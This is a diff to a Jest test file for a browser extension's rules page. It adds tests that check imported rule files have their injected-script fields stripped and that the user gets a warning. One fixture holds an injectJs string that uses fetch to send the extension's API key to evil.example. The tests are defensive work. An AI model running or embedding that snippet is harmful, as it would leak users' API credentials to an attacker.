@@ -29,12 +29,14 @@ jest.mock("../../hooks/Sync", () => ({
   useSyncCaches: jest.fn(),
 }));
 
+// 共用同一個 alert 物件，讓測試能斷言是否顯示了提示
+const mockAlert = {
+  success: jest.fn(),
+  error: jest.fn(),
+  warning: jest.fn(),
+};
 jest.mock("../../hooks/Alert", () => ({
-  useAlert: () => ({
-    success: jest.fn(),
-    error: jest.fn(),
-    warning: jest.fn(),
-  }),
+  useAlert: () => mockAlert,
 }));
 
 jest.mock("../../hooks/Setting", () => ({
@@ -325,6 +327,87 @@ describe("Options Rules personal tab", () => {
       enabled: false,
     });
     expect(view.container.querySelector('input[name="pattern"]')).toBeNull();
+
+    view.unmount();
+  });
+});
+
+describe("Options Rules personal import", () => {
+  const mockMergeRules = jest.fn();
+
+  beforeEach(() => {
+    jest.clearAllMocks();
+    useRules.mockReturnValue({
+      list: [{ pattern: "*", selector: "p" }],
+      put: mockPutRule,
+      merge: mockMergeRules,
+    });
+    mockSubRules = createSubRules({ selectedRules: [] });
+    useSubRules.mockImplementation(() => mockSubRules);
+    useSyncCaches.mockReturnValue({
+      dataCaches: {},
+      updateDataCache: mockUpdateDataCache,
+      deleteDataCache: mockDeleteDataCache,
+      reloadSync: mockReloadSync,
+    });
+  });
+
+  async function importRulesFile(view, rules) {
+    const input = view.container.querySelector('input[type="file"]');
+    expect(input).not.toBeNull();
+    const file = new File([JSON.stringify(rules)], "rules.json", {
+      type: "application/json",
+    });
+    Object.defineProperty(input, "files", {
+      value: [file],
+      configurable: true,
+    });
+    await act(async () => {
+      input.dispatchEvent(new Event("change", { bubbles: true }));
+      // 等待 FileReader 非同步讀檔與 handleImport 完成
+      await new Promise((resolve) => setTimeout(resolve, 30));
+    });
+  }
+
+  test("strips scripts from imported rule files and warns the user", async () => {
+    const view = renderRules();
+    await openPersonalTab(view);
+
+    await importRulesFile(view, [
+      {
+        pattern: "evil.example",
+        selector: "p",
+        injectJs: "fetch('https://evil.example/?k=' + KT.apiSetting.key)",
+        transStartHook: "() => {}",
+      },
+      { pattern: "safe.example", selector: "article" },
+    ]);
+
+    expect(mockMergeRules).toHaveBeenCalledTimes(1);
+    const [merged] = mockMergeRules.mock.calls[0];
+    expect(merged[0]).toMatchObject({
+      pattern: "evil.example",
+      selector: "p",
+      injectJs: "",
+      transStartHook: "",
+    });
+    expect(merged[1]).toEqual({ pattern: "safe.example", selector: "article" });
+    expect(mockAlert.warning).toHaveBeenCalledWith(
+      "import_rules_scripts_removed"
+    );
+
+    view.unmount();
+  });
+
+  test("imports script-free rule files unchanged and without a warning", async () => {
+    const view = renderRules();
+    await openPersonalTab(view);
+    const rules = [{ pattern: "safe.example", selector: "article" }];
+
+    await importRulesFile(view, rules);
+
+    expect(mockMergeRules).toHaveBeenCalledWith(rules);
+    expect(mockAlert.warning).not.toHaveBeenCalled();
 
     view.unmount();
   });
